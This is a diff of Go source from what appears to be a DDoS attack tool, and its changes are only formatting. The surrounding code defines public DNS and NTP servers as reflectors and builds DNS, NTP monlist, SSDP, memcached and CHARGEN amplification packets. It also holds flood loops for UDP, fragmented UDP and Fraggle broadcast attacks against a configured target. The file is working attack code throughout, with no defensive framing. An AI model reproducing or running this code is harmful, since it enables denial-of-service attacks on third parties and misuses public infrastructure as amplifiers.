@@ -12,19 +12,33 @@ import (
 )
 
 var DNSReflectors = []string{
-    "8.8.8.8", "8.8.4.4", "1.1.1.1", "9.9.9.9",
-    "208.67.222.222", "208.67.220.220", "64.6.64.6",
-    "77.88.8.8", "94.140.14.14", "185.228.168.9",
+    "8.8.8.8",
+    "8.8.4.4",
+    "1.1.1.1",
+    "9.9.9.9",
+    "208.67.222.222",
+    "208.67.220.220",
+    "64.6.64.6",
+    "77.88.8.8",
+    "94.140.14.14",
+    "185.228.168.9",
 }
 
 var NTPReflectors = []string{
-    "129.6.15.28", "129.6.15.29", "132.163.97.1",
-    "132.163.97.2", "132.163.97.3",
+    "129.6.15.28",
+    "129.6.15.29",
+    "132.163.97.1",
+    "132.163.97.2",
+    "132.163.97.3",
 }
 
 var DNSDomains = []string{
-    "google.com", "cloudflare.com", "amazon.com",
-    "microsoft.com", "facebook.com", "youtube.com",
+    "google.com",
+    "cloudflare.com",
+    "amazon.com",
+    "microsoft.com",
+    "facebook.com",
+    "youtube.com",
 }
 
 func BuildDNSQuery(Domain string) []byte {
@@ -56,21 +70,20 @@ func BuildNTPMonlist() []byte {
 }
 
 func BuildSSDPSearch(Target string) []byte {
-    Msg := fmt.Sprintf(
-        "M-SEARCH * HTTP/1.1\r\n"+
-        "HOST: %s:1900\r\n"+
-        "MAN: \"ssdp:discover\"\r\n"+
-        "ST: ssdp:all\r\n"+
-        "MX: 1\r\n\r\n",
-        Target,
-    )
+    Msg := fmt.Sprintf("M-SEARCH * HTTP/1.1\r\n"+ "HOST: %s:1900\r\n"+ "MAN: \"ssdp:discover\"\r\n"+ "ST: ssdp:all\r\n"+ "MX: 1\r\n\r\n", Target)
     return []byte(Msg)
 }
 
 func BuildMemcachedStats() []byte {
     return []byte{
-        0x00, 0x01, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00,
+        0x00,
+        0x01,
+        0x00,
+        0x00,
+        0x00,
+        0x00,
+        0x00,
+        0x00,
     }
 }
 
@@ -86,9 +99,9 @@ func UDPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     Addr := fmt.Sprintf("%s:%d", Cfg.IP, Cfg.Port)
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Conn, Err := net.DialTimeout("udp", Addr, 3*time.Second)
         if Err != nil {
@@ -109,9 +122,9 @@ func UDPFragExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     FragSize := 1400
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Conn, Err := net.DialTimeout("udp", Addr, 3*time.Second)
         if Err != nil {
@@ -140,9 +153,9 @@ func UDPFragExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 func DNSAMPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Reflector := DNSReflectors[rand.Intn(len(DNSReflectors))]
         Addr := fmt.Sprintf("%s:53", Reflector)
@@ -164,9 +177,9 @@ func NTPAMPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     Pkt := BuildNTPMonlist()
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Reflector := NTPReflectors[rand.Intn(len(NTPReflectors))]
         Addr := fmt.Sprintf("%s:123", Reflector)
@@ -187,9 +200,9 @@ func SSDAMPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     Payload := BuildSSDPSearch(Cfg.IP)
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Addr := fmt.Sprintf("%s:1900", random.RandomIP())
         Conn, Err := net.DialTimeout("udp", Addr, 3*time.Second)
@@ -209,9 +222,9 @@ func MEMCACHEDExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     Payload := BuildMemcachedStats()
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Addr := fmt.Sprintf("%s:11211", random.RandomIP())
         Conn, Err := net.DialTimeout("udp", Addr, 3*time.Second)
@@ -230,9 +243,9 @@ func MEMCACHEDExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 func CHARGENExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Addr := fmt.Sprintf("%s:19", random.RandomIP())
         Conn, Err := net.DialTimeout("udp", Addr, 3*time.Second)
@@ -253,9 +266,9 @@ func FRAGGLEExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     Payload := []byte("FRAGGLE")
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Addr := fmt.Sprintf("255.255.255.255:%d", random.RandomInt(1, 1024))
         Conn, Err := net.DialTimeout("udp", Addr, 3*time.Second)
